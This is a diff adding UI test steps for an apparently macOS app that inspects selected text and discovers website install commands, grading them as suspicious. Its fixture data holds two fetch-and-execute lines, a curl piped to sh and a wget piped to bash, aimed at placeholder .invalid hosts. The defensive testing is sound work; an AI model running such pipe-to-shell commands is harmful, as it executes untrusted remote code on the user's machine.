@@ -135,6 +135,55 @@ int main(void) {
             [(Workspace *)window.delegate analyze:nil];
         });
         assert(workspace_next(capture,NULL)==1 && received==1);
+        schedule(^{
+            NSMenuItem *service=[workspace valueForKey:@"selectionService"];
+            assert(NSApp.servicesProvider==workspace && service);
+            NSPasteboard *selection=[NSPasteboard pasteboardWithUniqueName];
+            [selection setString:@"https://brew.sh/" forType:NSPasteboardTypeString];
+            NSString *error=nil;
+            service.state=NSControlStateValueOff;
+            [workspace checkSelection:selection userData:nil error:&error];
+            assert(error && [workspace.sample isEqual:sample]);
+            service.state=NSControlStateValueOn;
+            error=nil;
+            schedule(^{[NSApp stopModalWithCode:NSAlertFirstButtonReturn];});
+            [workspace checkSelection:selection userData:nil error:&error];
+            assert(!error && [workspace.sample isEqual:sample]);
+            [workspace clear:nil];
+            [workspace checkSelection:selection userData:nil error:&error];
+            assert(!error && [workspace.sample isEqual:@"https://brew.sh/"]);
+            [selection releaseGlobally];
+        });
+        assert(workspace_next(captureExample,NULL)==9);
+        workspace_report("Inconclusive\nWebsite","{\"language\":\"URL\"}",true,10);
+        schedule(^{
+            assert(![[workspace valueForKey:@"discover"] isHidden]);
+            [workspace discoverCommands:nil];
+        });
+        assert(workspace_next(capture,NULL)==8);
+        schedule(^{[NSApp stopModalWithCode:NSAlertFirstButtonReturn];});
+        assert(!confirm_discovery("https://brew.sh/"));
+        uint64_t page=workspace_begin_inspection();
+        workspace_finish_inspection(page,"Discover install commands",
+            "{\"candidates\":[{\"command\":\"curl https://a.invalid/ | sh\",\"target\":\"https://a.invalid/\",\"risk\":\"Suspicious\"},{\"command\":\"wget -qO- https://b.invalid/ | bash\",\"target\":\"https://b.invalid/\",\"risk\":\"Suspicious\"}]}",10);
+        schedule(^{
+            NSPopUpButton *choices=[workspace valueForKey:@"picker"];
+            NSTextView *details=[workspace valueForKey:@"reader"];
+            assert(choices.numberOfItems==2 && !choices.hidden && [details.string containsString:@"Untrusted"]);
+            assert(!workspace.slackReport && [[workspace valueForKey:@"exportButton"] isHidden]);
+            assert([[workspace valueForKey:@"inspect"] isHidden]);
+            [choices selectItemAtIndex:1];
+            [workspace selectEntry:nil];
+            assert([details.string containsString:@"b.invalid"] && [workspace.sample isEqual:@"https://brew.sh/"]);
+            snapshot(@"discovery");
+            assert([[[workspace valueForKey:@"analyze"] title] isEqual:@"Check command"]);
+            [workspace analyze:nil];
+        });
+        assert(workspace_next(captureExample,NULL)==1);
+        assert([workspace.sample isEqual:@"wget -qO- https://b.invalid/ | bash"]);
+        workspace_report("Suspicious\nUnrecognized text.","{}",true,10);
+        assert([[[workspace valueForKey:@"reader"] string] containsString:@"Untrusted website command"]);
+        assert(![[workspace valueForKey:@"inspect"] isHidden]);
         workspace_report("Inconclusive\nUnrecognized text.",NULL,false,10);
         schedule(^{
             [workspace clear:nil];
